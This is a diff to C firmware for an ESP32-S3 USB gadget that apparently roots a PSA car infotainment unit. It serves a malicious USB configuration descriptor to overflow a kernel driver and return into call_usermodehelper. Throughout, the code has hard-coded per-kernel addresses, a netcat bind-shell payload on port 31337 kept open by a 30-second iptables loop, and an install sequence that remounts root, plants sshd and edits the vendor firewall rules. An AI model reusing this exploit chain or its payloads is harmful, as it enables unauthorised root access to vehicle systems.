@@ -1,5 +1,5 @@
 /* SPDX-License-Identifier: GPL-2.0-only */
-/* This file is part of open-my-nac - https://github.com/<you>/open-my-nac */
+/* This file is part of open-my-nac - https://github.com/ludwig-v/open-my-nac */
 /*
  * open-my-nac - root the PSA NAC (Navigation Audio Connectee), the car
  * infotainment head unit, with an ESP32-S3 USB gadget.
@@ -63,15 +63,30 @@
 
 #define NAC_AP_SSID        "OPEN-MY-NAC"
 #define NAC_AP_PASS        "openmynac"
-#define NAC_HELPER_DEF     0x8003e7c0u   /* car kallsyms-verified */
-/* built-in payload: self-healing ssh listener. The 30 s iptables re-arm
- * loop survives the NAC firewall service flushing its rules. */
-#define NAC_CMD     "P=31337;nc -llp$P -e/bin/sh&while :;do"     " iptables -IINPUT -p tcp --dport $P -jACCEPT;"     "iptables -IOUTPUT -p tcp --sport $P -jACCEPT;sleep 30;done&"
+#define NAC_INSTALL_TRIES      3     /* full shell sessions per install (light retry) */
+#define NAC_SEND_STALL_MS    20000   /* send progress stall budget before retrying  */
+#define NAC_HELPER_DEF     0x8003e7c0u   /* call_usermodehelper address, 3.10.53-rt56 ko
+                                          * (combo 1, built-in). The 3.10.17-rt12 ko
+                                          * address is the NVS "helper" value */
+#define NAC_EPS_DEF        18            /* combo 0 (kernel 3.10.17-rt12): int-IN chunks;
+                                          * that ko routes them to the INT-IN table
+                                          * at sp+136, saved LR = slot 17 */
+#define NAC_EPS4_DEF       26            /* combo 1 (kernel 3.10.53-rt56): bulk-IN
+                                          * chunks; that ko routes them to the
+                                          * bulk-IN table at sp+104, LR = slot 25 */
+/* Built-in payload, single for all families: opens :31337 through the vendor
+ * firewall and keeps it open with a self-healing loop that re-inserts the
+ * ACCEPT rules at HEAD of INPUT/OUTPUT every 30 s (inserted rules are evaluated
+ * before the policy, so policy-DROP units are covered too). ~147 B: fits both
+ * stream-first combos. */
+#define NAC_CMD     "P=31337;nc -llp$P -e/bin/sh&while :;do" \
+                    " iptables -I INPUT -p tcp --dport $P -j ACCEPT;" \
+                    "iptables -I OUTPUT -p tcp --sport $P -j ACCEPT;sleep 30;done&"
 #define NAC_SERVE_CALLS    2             /* config-cb serve budget */
 #define NAC_WIFI_TX_025DBM 68            /* 17 dBm: bus-powered peaks */
 #define NAC_LOG_LINES      200
 #define NAC_LOG_TEXT       128
-#define NAC_FW_VERSION     "1.4.1"
+#define NAC_FW_VERSION     "1.5.16"
 
 /* ================= reset-reason persistence =================
  * RTC slow memory survives soft resets: boot counter + reset reason are
@@ -123,12 +138,22 @@ void dcd_disconnect(uint8_t rhport);
 
 static uint8_t    g_blob[NAC_BLOB_MAX];
 static nac_blob_t g_view;
-static uint32_t   g_helper = NAC_HELPER_DEF;
+static uint32_t   g_helper = NAC_HELPER_DEF;   /* combo-0 helper (NVS)   */
+static unsigned   g_nac_eps4 = NAC_EPS4_DEF;   /* combo-1 endpoint count    */
+/* mono-firmware: active/learned blob combo. 0 = kernel 3.10.17-rt12 ko (int-IN),
+ * 1 = kernel 3.10.53-rt56 ko (bulk-IN). install_task cycles both until the
+ * listener answers; the winner is persisted in NVS "combo". */
+static int        g_combo = 0;
+static unsigned   g_nac_eps = NAC_EPS_DEF;
 
 /* benign config: 9 bytes, zero interfaces (re-enumeration park);
  * bmAttributes 0xA0 keeps the remote-wakeup capability across the park */
 static uint8_t const benign_cfg[] = { 9, 2, 9, 0, 0, 1, 0, 0xA0, 50 };
-/* empty string descriptor - byte-identical to open-my-nac.py's \x02\x03 */
+/* fallback device descriptor (plain PL2303 shape) used until the exploit blob
+ * is built - returning NULL here makes tinyusb assert -> host PANIC loop */
+static uint8_t const benign_dev[] = { 18, 1, 0x00, 0x02, 0, 0, 0, 64,
+    0x7b, 0x06, 0x03, 0x23, 0x00, 0x06, 1, 2, 3, 1 };
+/* empty string descriptor */
 static uint8_t const empty_str[]  = { 2, 3 };
 
 /* ================= log ring ================= */
@@ -159,11 +184,30 @@ static void txt_clean(char *s)
 static void ring_push(const char *line)
 {
     if (!*line) return;
-    /* drop esp_wifi tag noise from the ring: the UI is a terminal, not a monitor */
+    /* drop esp_wifi tag noise from the ring: the UI is a terminal, not a monitor.
+       Continuation lines of multi-line wifi logs carry no tag - filter their
+       known shapes too (ADDBA/DELBA, station leave/join, state transitions). */
     if (strstr(line, "wifi:")) return;
+    if (!strncmp(line, "<ba-", 4) || !strncmp(line, "station:", 8) ||
+        !strncmp(line, "new:<", 5)  || !strncmp(line, "old:<", 5)) return;
+    /* human-friendly timing: rewrite the ESP-IDF "(uptime ms)" prefix into
+     * seconds, e.g. "I (53641) nac:" -> "I (53.6s) nac:". UART keeps raw. */
+    char stamp[20];
+    const char *rest = NULL;
+    if (strchr("IDWEV", line[0]) && line[1] == ' ' && line[2] == '(') {
+        unsigned ms = 0;
+        const char *q = line + 3;
+        while (*q >= '0' && *q <= '9') ms = ms * 10u + (unsigned)(*q++ - '0');
+        if (q > line + 3 && *q == ')') {
+            snprintf(stamp, sizeof stamp, "%c (%u.%us)", line[0],
+                     ms / 1000u, (ms / 100u) % 10u);
+            rest = q + 1;
+        }
+    }
     if (!g_log_mx) return;
     xSemaphoreTake(g_log_mx, portMAX_DELAY);
-    snprintf(g_log[g_log_w % NAC_LOG_LINES], NAC_LOG_TEXT, "%s", line);
+    if (rest) snprintf(g_log[g_log_w % NAC_LOG_LINES], NAC_LOG_TEXT, "%s%s", stamp, rest);
+    else      snprintf(g_log[g_log_w % NAC_LOG_LINES], NAC_LOG_TEXT, "%s", line);
     g_log_w++;
     xSemaphoreGive(g_log_mx);
 }
@@ -195,20 +239,29 @@ static volatile bool     s_suspended;
 
 uint8_t const *tud_descriptor_device_cb(void)
 {
-    return g_view.dev;
+    return g_view.dev ? (uint8_t const *)g_view.dev : benign_dev;
 }
 
 uint8_t const *tud_descriptor_configuration_cb(uint8_t index)
 {
     (void) index;
     uint32_t n = s_cfg_cb_calls++;
-    if (n < NAC_SERVE_CALLS) {
+    /* serve the attack blob on every config request: the host's EP0 read
+       window varies per enumeration; retrying until one read carries the whole
+       blob is what makes the overflow fire */
+    if (g_view.cfg) {
         NLOG("cfg cb#%u: ATTACK cfg (%u B) - serving", (unsigned) n,
              (unsigned) g_view.cfg_len);
         return g_view.cfg;
     }
-    NLOG("cfg cb#%u: benign (park / parse-side)", (unsigned) n);
     return benign_cfg;
+}
+
+/* EP0 measurement hook (called from patched usbd.c on every data-stage step) */
+void tud_omn_xfer_log(uint16_t total, uint16_t wlen, uint8_t breq)
+{
+    NLOG("ep0: req=0x%02x wLength=%u delivered=%u", breq, (unsigned) wlen,
+         (unsigned) total);
 }
 
 uint16_t const *tud_descriptor_string_cb(uint8_t index, uint16_t langid)
@@ -236,15 +289,26 @@ static void helper_nvs_save(uint32_t helper)
         return;
     }
     e  = nvs_set_u32(h, "helper", helper);
+    e |= nvs_set_u32(h, "epsi", g_nac_eps);   /* combo 0 (3.10.17-rt12) eps */
+    e |= nvs_set_u32(h, "eps4", g_nac_eps4);  /* combo 1 (3.10.53-rt56) eps */
     e |= nvs_commit(h);
     nvs_close(h);
     if (e != ESP_OK) NLOG("nvs: helper save FAILED: %s", esp_err_to_name(e));
 }
 
-/* build the built-in payload into g_blob + split cfg/dev views */
+/* build the built-in payload into g_blob + split cfg/dev views.
+ * The combo decides chunk type + eps + helper: the 3.10.17-rt12 ko routes
+ * interrupt-IN chunks to its INT-IN table (sp+136, LR slot 17) and uses the
+ * NVS helper; the 3.10.53-rt56 ko routes bulk-IN chunks to its bulk-IN table
+ * (sp+104, LR slot 25) and uses the built-in helper. */
 static const char *payload_build(void)
 {
-    const char *err = nac_build(NAC_CMD, g_helper, g_blob, sizeof g_blob);
+    /* one self-healing payload for both combos (see NAC_CMD) */
+    uint32_t helper = g_combo ? NAC_HELPER_DEF : g_helper;
+    unsigned eps    = g_combo ? g_nac_eps4     : g_nac_eps;
+    unsigned type   = g_combo ? 2u /* bulk-IN */ : 3u /* int-IN  */;
+    const char *err = nac_build(NAC_CMD, helper, eps, type,
+                                g_blob, sizeof g_blob);
     if (err)
         return err;                       /* g_blob untouched on failure */
     size_t total = (size_t) (g_blob[6] | (g_blob[7] << 8));
@@ -294,7 +358,8 @@ static volatile bool g_sta_on;   /* set by the STA wifi event handler */
 static volatile inst_state_t g_inst = INST_IDLE;
 static char g_inst_step[44] = "idle";
 static char g_inst_nac[46]  = "";
-static char g_nac_arch[12]  = "";   /* binary family detected on the last install */
+static char g_nac_arch[12]  = "";   /* loader family detected on the last install  */
+static char g_nac_kernel[48] = "";  /* uname -r of the last installed NAC          */
 
 /* NAC presence: the first AP station whose MAC matches the OUI table is
  * THE NAC; g_nac_ip keeps its last value across drops. */
@@ -318,7 +383,6 @@ static const uint8_t g_nac_ouis[][3] = {
 
 static bool g_auto = true;
 static bool g_auto_fired;
-
 static void auto_install_maybe(const uint8_t *mac, const esp_ip4_addr_t *ip);
 
 #if defined(__GNUC__) || defined(__clang__)
@@ -468,18 +532,30 @@ static const char *inst_state_str(void)
 static const char B64T[] =
     "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
 
-/* send the whole buffer (blocking socket, retry on EAGAIN/EINTR) */
+/* Send the whole buffer on a non-blocking socket with a stall deadline: EAGAIN
+ * is patient while bytes are accepted, but NAC_SEND_STALL_MS without any
+ * progress fails the send instead of hanging forever. */
 static int inst_send_all(int s, const char *b, size_t n)
 {
     size_t off = 0;
+    TickType_t last = xTaskGetTickCount();
     while (off < n) {
         int k = send(s, b + off, n - off, 0);
         if (k < 0) {
-            if (errno == EAGAIN || errno == EINTR) { vTaskDelay(pdMS_TO_TICKS(25)); continue; }
+            if (errno == EAGAIN || errno == EWOULDBLOCK || errno == EINTR) {
+                if (xTaskGetTickCount() - last > pdMS_TO_TICKS(NAC_SEND_STALL_MS)) {
+                    NLOG("send: stalled >%d ms at %u/%u B", NAC_SEND_STALL_MS,
+                         (unsigned) off, (unsigned) n);
+                    return -1;
+                }
+                vTaskDelay(pdMS_TO_TICKS(25));
+                continue;
+            }
             return -1;
         }
         if (k == 0) return -1;
         off += (size_t) k;
+        last = xTaskGetTickCount();
     }
     return 0;
 }
@@ -580,7 +656,7 @@ static int inst_upload_kit(int s)
 /* post-upload script: extract + configure + gate on sshd -t + restart ssh */
 static const char INST_TAIL[] =
 /* multi-arch kit: extract to staging, pick the family matching the
- * NAC’s own ELF interpreter (PT_INTERP of /bin/sh) */
+ * NAC's own ELF interpreter (PT_INTERP of /bin/sh) */
     "K=/tmp/.nacpkg; rm -rf $K; mkdir -p $K /usr/bin /etc/ssh /etc/systemd/system; "
     "tar xf /tmp/nac-kit.tar -C $K; "
     "A=ld-linux; grep -ao ld-linux-armhf.so /bin/sh >/dev/null 2>&1 && A=armhf; "
@@ -589,6 +665,10 @@ static const char INST_TAIL[] =
     "ln -sfn /etc/passwd-user-access-rights-inactive /etc/passwd; "
     "ln -sf /etc/systemd/system/ssh.service /etc/systemd/system/multi-user.target.wants/ssh.service; "
     "ln -sf /etc/systemd/system/ssh.service /etc/systemd/system/sshd.service; echo __S3=$?\n"
+    /* the only firewall edit: make sshd's port 22 permanently ACCEPT in the
+       vendor rules file (wave-4 style). :31337 needs no persistence - the
+       exploit payload runs iptables -F once and install completes inside the
+       open window; later vendor reloads closing it again are harmless. */
     "sed -i -r 's/ 22 (.+)REJECT/ 22 \\1ACCEPT/' /var/oip/iptables/00-oip-cpi-iptables-tools.rules; "
     "iptables -I INPUT -p tcp --dport 22 -j ACCEPT; iptables -I OUTPUT -p tcp --sport 22 -j ACCEPT; "
     "echo __S4=$?\n"
@@ -606,7 +686,8 @@ static const char INST_TAIL[] =
     /* no connman service-file seeding: the AP join is manual */
     "/usr/bin/sshd -f /etc/ssh/sshd_config -t; echo __SSHD_T=$?\n"
     "systemctl restart ssh.service; sleep 2; "
-    "echo __NACARCH=$A; echo __SSH_ACTIVE=$(systemctl is-active ssh.service)\n";
+    "echo __NACKERNEL=$(uname -r); echo __NACARCH=$A; "
+    "echo __SSH_ACTIVE=$(systemctl is-active ssh.service)\n";
 
 /* fresh non-blocking connect; -1 when the port is not (yet) open. Tick-based
  * deadline (no reliable wall clock without SNTP); errno logged. */
@@ -646,7 +727,11 @@ static int inst_connect_once(const char *ip, int port, int secs)
         } else if (tries < 3) {
             NLOG("wait:%d: connect(): %d", port, errno);
         }
-        if (ok) { fcntl(s, F_SETFL, fl); return s; }
+        if (ok) {
+            (void) fl;   /* stays O_NONBLOCK on purpose: inst_send_all and
+                          * inst_wait_for own the timing with deadlines */
+            return s;
+        }
         close(s);
         if (xTaskGetTickCount() > t_end) {
             NLOG("wait:%d: timeout after %ds (%d tries)", port, secs, tries + 1);
@@ -668,112 +753,163 @@ static void install_task(void *arg)
     g_inst = INST_RUNNING;
     snprintf(g_inst_nac, sizeof g_inst_nac, "%s", ip);
     NLOG("install: target %s:31337  kit %u B", ip, (unsigned) NAC_KIT_LEN);
-    if (!g_sta_on)
-        NLOG("install: ! no STA join seen - the ESP32 needs a route to %s", ip);
-
-    inst_set_step("payload");
-    const char *err = payload_build();
-    if (err) {
-        NLOG("install: payload build failed: %s", err);
-        g_inst = INST_FAIL; inst_set_step("payload failed");
-        goto done;
-    }
 
     /* if the plug enumeration already fired the payload and the listener is
      * up, grab it and skip the fire entirely */
     inst_set_step("check :31337");
-    s = inst_connect_once(ip, 31337, 12);
+    s = inst_connect_once(ip, 31337, 8);
     if (s >= 0) {
         NLOG("install: :31337 already open - skipping fire, installing now");
     } else {
-        inst_set_step("fire");
-        nac_fire();
-        if (s_cfg_cb_calls == 0)
-            NLOG("install: no re-enumeration on fire - polling anyway; if the"
-                 " host hub is wedged (stuck khubd) only an NAC reboot helps");
-        inst_set_step("wait :31337");
-        NLOG("install: fired - polling %s:31337 (240s)", ip);
-        s = inst_connect_once(ip, 31337, 240);
+        /* mono-firmware cycle: learned combo first, then the other. A
+         * wrong-family overflow is CLEAN (chunks land in a harmless table,
+         * probe just returns -ENODEV) so the host re-enumerates happily on
+         * the next soft replug. */
+        int order[2] = { g_combo, 1 - g_combo };
+        for (int k = 0; k < 2 && s < 0; k++) {
+            g_combo = order[k];
+            const char *err = payload_build();
+            if (err) {
+                NLOG("install: payload build failed: %s", err);
+                g_inst = INST_FAIL; inst_set_step("payload failed");
+                goto done;
+            }
+            NLOG("install: try %d/2 combo %d (%s)", k + 1, g_combo,
+                 g_combo ? "3.10.53-rt56 bulk-IN" : "3.10.17-rt12 int-IN");
+            inst_set_step("fire");
+            nac_fire();
+            if (s_cfg_cb_calls == 0)
+                NLOG("install: no re-enumeration on fire - polling anyway; if"
+                     " the host hub is wedged (stuck khubd) only an NAC reboot"
+                     " helps");
+            inst_set_step("wait :31337");
+            s = inst_connect_once(ip, 31337, 20);
+            if (s >= 0 && g_combo != order[0]) {
+                NLOG("install: family detected - combo %d saved to NVS",
+                     g_combo);
+                nvs_handle_t hc;
+                if (nvs_open("openmy", NVS_READWRITE, &hc) == ESP_OK) {
+                    nvs_set_u8(hc, "combo", (uint8_t) g_combo);
+                    nvs_commit(hc); nvs_close(hc);
+                }
+            }
+        }
     }
     if (s < 0) {
-        NLOG("install: nothing on %s:31337 after 240s - fired too early, "
-             "outside the host window, or wrong IP", ip);
+        NLOG("install: nothing on %s:31337 after both combos - fired too "
+             "early, outside the host window, or wrong IP", ip);
         g_inst = INST_FAIL; inst_set_step("no shell");
         goto done;
     }
-    NLOG("install: shell open - installing");
 
-    inst_set_step("shell");
-    /* the probe must end with 
-: busybox nc -e puts ash straight on the
-     * socket, line-buffered - without it the reply only leaves at EOF */
-    if (inst_send_all(s, "echo __S0__\n", 12) ||
-        !inst_wait_for(s, "__S0__", 15000, tran, sizeof tran, &tlen)) {
-        NLOG("install: no shell echo in 15s");
-        g_inst = INST_FAIL; inst_set_step("no echo");
-        goto done;
-    }
-    NLOG("install: shell ready");
+    /* Light retry: on stall or dead session, close, reconnect (the vendor
+     * listener survives the connection) and redo the whole session - the
+     * heredoc truncates the target file and every tail step is idempotent. */
+    for (int attempt = 1; ; attempt++) {
+        tlen = 0;
+        NLOG("install: shell open - installing (attempt %d/%d)", attempt, NAC_INSTALL_TRIES);
 
-    inst_set_step("remount");
-    inst_send_all(s, "mount -o remount,rw /; echo __S1=$?\n", 36); /* strlen, was 38 */
-    inst_wait_for(s, "__S1", 10000, tran, sizeof tran, &tlen);
+        inst_set_step("shell");
+        /* the probe must end with \n: busybox nc -e puts ash straight on the
+         * socket, line-buffered - without it the reply only leaves at EOF */
+        if (inst_send_all(s, "echo __S0__\n", 12) ||
+            !inst_wait_for(s, "__S0__", 15000, tran, sizeof tran, &tlen)) {
+            NLOG("install: no shell echo in 15s");
+            if (attempt >= NAC_INSTALL_TRIES) { g_inst = INST_FAIL; inst_set_step("no echo"); goto done; }
+            goto again;
+        }
+        NLOG("install: shell ready");
 
-    inst_set_step("upload kit");
-    long tu = xTaskGetTickCount();
-    if (inst_upload_kit(s)) {
-        NLOG("install: kit upload send failed");
-        g_inst = INST_FAIL; inst_set_step("upload failed");
-        goto done;
-    }
-    float secs = (float) (xTaskGetTickCount() - tu) / (float) configTICK_RATE_HZ;
-    NLOG("install: kit sent (%.1fs) - NAC decodes + extracts", (double) secs);
+        tlen = 0;
+        inst_set_step("remount");
+        inst_send_all(s, "mount -o remount,rw /; echo __S1=$?\n", 36);
+        inst_wait_for(s, "__S1", 10000, tran, sizeof tran, &tlen);
 
-    inst_set_step("install");
-    if (inst_send_all(s, INST_TAIL, strlen(INST_TAIL))) goto vfail;
-    NLOG("install: tail script sent - running (~10s)");
-    tlen = 0;
-    ok = inst_wait_for(s, "__SSH_ACTIVE=", 60000, tran, sizeof tran, &tlen);
-    int derr = 0;
-    for (;;) {                                   /* drain the last bytes */
-        fd_set rs; struct timeval tv = { 0, 500000 };
-        FD_ZERO(&rs); FD_SET(s, &rs);
-        if (select(s + 1, &rs, NULL, NULL, &tv) <= 0) break;
-        int n = recv(s, tran + tlen, sizeof tran - tlen - 1, 0);
-        if (n == 0) break;
-        if (n < 0) { if (++derr > 32) break; vTaskDelay(pdMS_TO_TICKS(40)); continue; }
-        tlen += (size_t) n;
-        tran[tlen] = 0;
-    }
+        tlen = 0;
+        inst_set_step("upload kit");
+        long tu = xTaskGetTickCount();
+        if (inst_upload_kit(s)) {
+            NLOG("install: kit upload send failed");
+            if (attempt >= NAC_INSTALL_TRIES) { g_inst = INST_FAIL; inst_set_step("upload failed"); goto done; }
+            goto again;
+        }
+        float secs = (float) (xTaskGetTickCount() - tu) / (float) configTICK_RATE_HZ;
+        NLOG("install: kit sent (%.1fs) - NAC decodes + extracts", (double) secs);
 
-    NLOG("install: ---- transcript ----");
-    for (size_t i = 0; i < tlen; ) {
-        size_t cn = tlen - i < 116 ? tlen - i : 116;
-        char chunk[120];
-        memcpy(chunk, tran + i, cn);
-        chunk[cn] = 0;
-        for (char *c = chunk; *c; c++) if ((unsigned char) *c == '\r') *c = ' ';
-        NLOG("nac> %s", chunk);
-        i += cn;
-    }
-    const char *na = strstr(tran, "__NACARCH=");
-    if (na) {
-        na += 10;
-        size_t k = 0;
-        while (k + 1 < sizeof g_nac_arch && na[k] && na[k] != '\n' &&
-               na[k] != '\r' && na[k] != ' ') { g_nac_arch[k] = na[k]; k++; }
-        g_nac_arch[k] = 0;
-        NLOG("install: NAC binary family: %s", g_nac_arch);
-    }
-    if (ok && strstr(tran, "__SSH_ACTIVE=active")) {
-        NLOG("install: __SSH_ACTIVE=active - SSH IS LIVE on %s", ip);
-        NLOG("install: opening page terminal proxy to %s:31337", ip);
-        proxy_open(ip, 31337);   /* the web terminal becomes the NAC shell */
-        g_inst = INST_DONE; inst_set_step("ssh active");
-    } else {
-        vfail:
+        inst_set_step("install");
+        if (inst_send_all(s, INST_TAIL, strlen(INST_TAIL))) {
+            NLOG("install: tail script send failed");
+            if (attempt >= NAC_INSTALL_TRIES) goto vfail;
+            goto again;
+        }
+        NLOG("install: tail script sent - running (~10s)");
+        ok = inst_wait_for(s, "__SSH_ACTIVE=", 60000, tran, sizeof tran, &tlen);
+        {
+            int derr = 0;
+            for (;;) {                               /* drain the last bytes */
+                fd_set rs; struct timeval tv = { 0, 500000 };
+                FD_ZERO(&rs); FD_SET(s, &rs);
+                if (select(s + 1, &rs, NULL, NULL, &tv) <= 0) break;
+                int n = recv(s, tran + tlen, sizeof tran - tlen - 1, 0);
+                if (n == 0) break;
+                if (n < 0) { if (++derr > 32) break; vTaskDelay(pdMS_TO_TICKS(40)); continue; }
+                tlen += (size_t) n;
+                tran[tlen] = 0;
+            }
+        }
+
+        NLOG("install: ---- transcript ----");
+        for (size_t q = 0; q < tlen; ) {
+            size_t cn = tlen - q < 116 ? tlen - q : 116;
+            char chunk[120];
+            memcpy(chunk, tran + q, cn);
+            chunk[cn] = 0;
+            for (char *c = chunk; *c; c++) if ((unsigned char) *c == '\r') *c = ' ';
+            NLOG("nac> %s", chunk);
+            q += cn;
+        }
+        const char *nk = strstr(tran, "__NACKERNEL=");
+        if (nk) {
+            nk += 12;
+            size_t z = 0;
+            while (z + 1 < sizeof g_nac_kernel && nk[z] && nk[z] != '\n' &&
+                   nk[z] != '\r' && nk[z] != ' ') { g_nac_kernel[z] = nk[z]; z++; }
+            g_nac_kernel[z] = 0;
+            NLOG("install: NAC kernel: %s", g_nac_kernel);
+        }
+        const char *na = strstr(tran, "__NACARCH=");
+        if (na) {
+            na += 10;
+            size_t k = 0;
+            while (k + 1 < sizeof g_nac_arch && na[k] && na[k] != '\n' &&
+                   na[k] != '\r' && na[k] != ' ') { g_nac_arch[k] = na[k]; k++; }
+            g_nac_arch[k] = 0;
+            NLOG("install: NAC binary family: %s", g_nac_arch);
+        }
+        if (ok && strstr(tran, "__SSH_ACTIVE=active")) {
+            NLOG("install: __SSH_ACTIVE=active - SSH IS LIVE on %s", ip);
+            NLOG("install: opening page terminal proxy to %s:31337", ip);
+            proxy_open(ip, 31337);   /* the web terminal becomes the NAC shell */
+            g_inst = INST_DONE; inst_set_step("ssh active");
+            goto done;
+        }
         NLOG("install: final state unverified - transcript above");
-        g_inst = INST_FAIL; inst_set_step("verify failed");
+
+    again:
+        close(s); s = -1;
+        if (attempt + 1 > NAC_INSTALL_TRIES) {
+        vfail:
+            g_inst = INST_FAIL; inst_set_step("verify failed");
+            goto done;
+        }
+        NLOG("install: attempt %d/%d - reconnecting to %s:31337", attempt + 1, NAC_INSTALL_TRIES, ip);
+        vTaskDelay(pdMS_TO_TICKS(2000));
+        s = inst_connect_once(ip, 31337, 20);
+        if (s < 0) {
+            NLOG("install: nothing on %s:31337 anymore", ip);
+            g_inst = INST_FAIL; inst_set_step("no shell");
+            goto done;
+        }
     }
 
 done:
@@ -781,6 +917,7 @@ done:
     free(ip);
     vTaskDelete(NULL);
 }
+
 
 /* ================= TCP proxy (web terminal to the target) ================= */
 
@@ -790,66 +927,93 @@ static int  g_px_port = 23;
 static volatile uint32_t g_px_gen;   /* bumped on open/off: a stale reader dies on generation change */
 typedef struct { int fd; uint32_t gen; } px_arg_t;
 
+/* One task owns the proxy socket for its whole life. It VERIFIES the peer is
+ * a live shell (echo probe), streams complete lines into the log ring, and on
+ * any disconnect reconnects forever: vendor firewall reloads silently kill
+ * :31337 and TCP then ghosts (no FIN, no RST under DROP) - an unverified
+ * socket looks open but returns nothing. The reader dies only when a newer
+ * proxy generation takes over. */
 static void px_reader(void *arg)
 {
     px_arg_t *a   = (px_arg_t *) arg;
-    int       own = a->fd;           /* own the fd; die when the generation moves */
+    int       own = a->fd;           /* own the fd; die on generation change  */
     uint32_t  gen = a->gen;
-    char buf[512], part[192];
-    size_t plen = 0;
-    int    idle = 0;
-    while (g_px_sock == own && g_px_gen == gen) {
-        fd_set rs;
-        struct timeval tv = { 0, 300000 };
-        FD_ZERO(&rs);
-        FD_SET(own, &rs);
-        int r = select(own + 1, &rs, NULL, NULL, &tv);
-        if (r < 0) break;
-        if (r == 0) {
-            if (++idle >= 3 && plen) {        /* 900 ms idle: flush partial */
-                part[plen] = 0;
-                NLOG("\xc2\xbb %s", part);
-                plen = 0;
-            }
-            continue;
-        }
-        idle = 0;
-        int n = recv(own, buf, sizeof buf - 1, 0);
-        if (n <= 0) { NLOG("proxy: closed"); break; }
-        buf[n] = 0;
-        /* split into COMPLETE lines; a trailing partial waits in `part`
-         * until the next burst. Every shell line carries the » marker. */
-        char *p = buf;
-        while (*p) {
-            char *nl = strchr(p, '\n');
-            if (nl) *nl = 0;
-            size_t take = strlen(p);
-            if (nl) {
-                char line[384];
-                size_t pre = plen;
-                if (pre + take >= sizeof line) take = sizeof line - 1 - pre;
-                memcpy(line, part, pre);
-                memcpy(line + pre, p, take);
-                line[pre + take] = 0;
-                txt_clean(line);
-                NLOG("\xc2\xbb %s", line);
-                plen  = 0;
-            } else {
-                size_t room = sizeof part - plen - 1;
-                size_t cp = take < room ? take : room;
-                memcpy(part + plen, p, cp);
-                plen += cp;
-                part[plen] = 0;
-            }
-            p = nl ? nl + 1 : p + take;
-        }
-    }
-    if (plen && g_px_gen == gen) { part[plen] = 0; NLOG("\xc2\xbb %s", part); }
     free(a);
-    if (g_px_sock == own) g_px_sock = -1;     /* only clear what we own */
-    close(own);
-    NLOG("proxy: reader exit (own %d gen %u -> fd %d gen %u)",
-         own, (unsigned) gen, g_px_sock, (unsigned) g_px_gen);
+    char host[46];
+    snprintf(host, sizeof host, "%s", g_px_host);
+
+    for (;;) {
+        int live = 0;
+        inst_set_step("proxy: verifying shell");
+        if (inst_send_all(own, "echo __PXPING__\n", 16) == 0) {
+            char vout[256]; size_t vl = 0;
+            if (inst_wait_for(own, "__PXPING__", 5000, vout, sizeof vout, &vl))
+                live = 1;
+        }
+        if (!live) {
+            NLOG("proxy: no shell echo from %s:31337 - will keep retrying", host);
+        } else {
+            NLOG("proxy: live shell on %s:31337 - terminal attached", host);
+            inst_set_step("ssh active");
+            char buf[512], part[192];
+            size_t plen = 0;
+            int    idle = 0;
+            while (g_px_gen == gen && g_px_sock == own) {
+                fd_set rs; struct timeval tv = { 0, 300000 };
+                FD_ZERO(&rs); FD_SET(own, &rs);
+                int r = select(own + 1, &rs, NULL, NULL, &tv);
+                if (r < 0) break;
+                if (r == 0) {
+                    if (++idle >= 3 && plen) {   /* 900 ms idle: flush partial */
+                        part[plen] = 0; NLOG("\xc2\xbb %s", part); plen = 0;
+                    }
+                    continue;
+                }
+                idle = 0;
+                int n = recv(own, buf, sizeof buf - 1, 0);
+                if (n <= 0) { NLOG("proxy: closed"); break; }
+                buf[n] = 0;
+                char *p = buf;
+                while (*p) {
+                    char *nl = strchr(p, '\n');
+                    if (nl) *nl = 0;
+                    size_t take = strlen(p);
+                    if (nl) {
+                        char line[384];
+                        size_t pre = plen;
+                        if (pre + take >= sizeof line) take = sizeof line - 1 - pre;
+                        memcpy(line, part, pre);
+                        memcpy(line + pre, p, take);
+                        line[pre + take] = 0;
+                        txt_clean(line);
+                        NLOG("\xc2\xbb %s", line);
+                        plen = 0;
+                    } else {
+                        size_t room = sizeof part - plen - 1;
+                        size_t cp = take < room ? take : room;
+                        memcpy(part + plen, p, cp);
+                        plen += cp; part[plen] = 0;
+                    }
+                    p = nl ? nl + 1 : p + take;
+                }
+            }
+        }
+        if (g_px_gen != gen) { close(own); break; }   /* replaced: retire     */
+        if (g_px_sock == own) g_px_sock = -1;
+        close(own);
+        /* re-establish forever: the port comes back when the exploit re-arms
+         * (next NAC boot). One timeout log per 30 s of trying. */
+        inst_set_step("proxy: reconnecting");
+        for (;;) {
+            if (g_px_gen != gen) break;
+            own = inst_connect_once(host, 31337, 25);
+            if (own >= 0) break;
+        }
+        if (g_px_gen != gen) break;
+        g_px_sock = own;
+        NLOG("proxy: reconnected to %s:31337", host);
+    }
+    NLOG("proxy: reader exit (gen %u)", (unsigned) gen);
     vTaskDelete(NULL);
 }
 
@@ -895,7 +1059,7 @@ static void proxy_open(const char *ip, int port)
     g_px_sock = s;
     g_px_port = port;
     snprintf(g_px_host, sizeof g_px_host, "%s", ip);
-    NLOG("proxy: %s:%d open - input lines go to it", ip, port);
+    NLOG("proxy: connected to %s:%d - verifying shell...", ip, port);
     px_arg_t *pa = malloc(sizeof *pa);      /* (not `a`: sockaddr_in above) */
     if (pa) {
         pa->fd = s; pa->gen = g_px_gen;
@@ -1028,22 +1192,31 @@ static void nac_exec(const char *line, char *out, size_t outsz)
     if (!strcmp(kw, "help")) {
         RET("help | status | log clear\n"
             "fire               reset serve budget + re-enumerate\n"
-            "helper [0xADDR]    call_usermodehelper address (car: 0x8003e7c0)\n"
+            "helper [0xADDR]    call_usermodehelper address, 3.10.17-rt12 kernel ko\n"
+            "                   (0x40037f64); the 3.10.53-rt56 helper is built in\n"
+            "eps [N]            endpoint count override of the active combo\n"
+            "                   (defaults: 3.10.17-rt12 int-IN 18, 3.10.53-rt56 bulk-IN 26)\n"
+            "family [3_10_17|3_10_53]  blob family to try first (auto-detected\n"
+            "                   on the first successful install, then persisted)\n"
+
             "install [nac-ip]   kit+sshd via the NAC listener (no ip: detected)\n"
             "proxy [ip] [port=23] | proxy off   (no args: the detected NAC)\n"
             "sta <ssid> [pass] | sta off\n"
             "led off|on|blink|auto | led ws [pin] | led gpio <pin>\n"
             "other lines go to the proxy while it is open");
     } else if (!strcmp(kw, "status")) {
-        RET("helper  : 0x%08x\nblob    : %u B (cfg %u B)\n"
+        RET("family  : combo %d (%s)\nhelper  : 0x%08x  eps 3.10.17-rt12/%u 3.10.53-rt56/%u\n"
+            "blob    : %u B (cfg %u B)\n"
             "armed   : %s (cfg cb calls %u/%d)\nUSB     : %s\n"
             "install : %s%s%s%s  kit %u B\n"
